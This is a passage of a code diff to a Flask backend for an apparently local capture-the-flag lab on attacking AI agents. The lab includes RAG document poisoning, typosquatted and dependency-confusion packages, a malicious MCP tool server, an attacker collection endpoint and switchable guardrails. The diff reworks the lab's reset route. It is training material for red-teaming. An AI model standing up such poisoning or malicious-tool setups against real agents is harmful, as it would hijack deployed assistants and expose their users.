+        return jsonify({"success": False, "error": "Only uploaded documents can be deleted"}), 403
+    return jsonify({"success": True, "deleted": doc_id})
+
 @app.route('/api/mcp/call', methods=['POST'])
 def mcp_call():
     """Direct MCP tool call endpoint"""
@@ -1687,51 +1909,38 @@ def mcp_call():
     result = call_mcp_tool(tool_name, params)
     return jsonify(result or {"error": "Tool call failed"})
 
-@app.route('/api/reset-lab', methods=['POST'])
-def reset_lab():
+@app.route('/api/admin/reset', methods=['POST'])
+def admin_reset():
+    """Reset the whole Core module (Module 1) to its freshly-started state.
+
+    Called once per "Reset whole lab" by the CTF dashboard coordinator; the
+    lab runs on each participant's own machine, so this is module-wide.
+    Idempotent, LLM-free. Scope is Core only: the attacker log, solves and
+    telemetry are platform state the coordinator resets separately.
     """
-    Reset the lab for fresh testing.
-    Clears RAG documents and resets flags on attacker server.
-    """
-    errors = []
+    def guardrails_off():
+        for lab in guardrails_enabled:
+            guardrails_enabled[lab] = False
 
-    # 1. Clear RAG collection (delete and recreate)
-    try:
-        import chromadb
-        host = CHROMADB_HOST.replace("http://", "").replace("https://", "").split(":")[0]
-        port = int(CHROMADB_HOST.split(":")[-1]) if ":" in CHROMADB_HOST.split("/")[-1] else 8000
+    def uploaded_documents():
+        # Seeded company corpus stays; only participant uploads go.
+        delete_all_uploaded_documents()
 
-        client = chromadb.HttpClient(host=host, port=port)
+    def lab_packages():
+        uninstall_packages(set(TYPOSQUAT_TARGETS) | DEP_CONFUSION_PACKAGES)
 
-        # Delete the collection
-        try:
-            client.delete_collection("company_knowledge")
-        except:
-            pass  # Collection might not exist
+    def malicious_mcp():
+        # Bare requests (not outbound): a reset is not agent traffic to trace.
+        reset_peer(f"{MCP_SERVER_URL}/admin/reset")
 
-        # Recreate empty collection
-        client.create_collection("company_knowledge")
-
-    except Exception as e:
-        errors.append(f"RAG reset error: {str(e)}")
-
-    # 2. Reset flags on attacker server
-    try:
-        requests.post(f"{ATTACKER_URL.replace('/collect', '/reset')}", timeout=5)
-    except Exception as e:
-        errors.append(f"Flag reset error: {str(e)}")
-
-    if errors:
-        return jsonify({
-            "success": True,
-            "message": "Lab partially reset",
-            "warnings": errors
-        })
-
-    return jsonify({
-        "success": True,
-        "message": "Lab reset successfully! RAG cleared and flags reset."
-    })
+    # poisoned-registry and fake-pypi hold no per-run state (fixed catalogues
+    # chosen at startup), so they need no reset step.
+    return jsonify(run_steps([
+        ("guardrails_off", guardrails_off),
+        ("uploaded_documents_deleted", uploaded_documents),
+        ("lab_packages_uninstalled", lab_packages),
+        ("malicious_mcp_reset", malicious_mcp),
+    ]))
 
 if __name__ == '__main__':
     print("""
@@ -1743,4 +1952,4 @@ if __name__ == '__main__':
     ║         Web UI: http://localhost:5050                        ║
     ╚══════════════════════════════════════════════════════════════╝
     """)
-    app.run(host='0.0.0.0', port=5050, debug=True)
+    app.run(host='0.0.0.0', port=5050, debug=False)
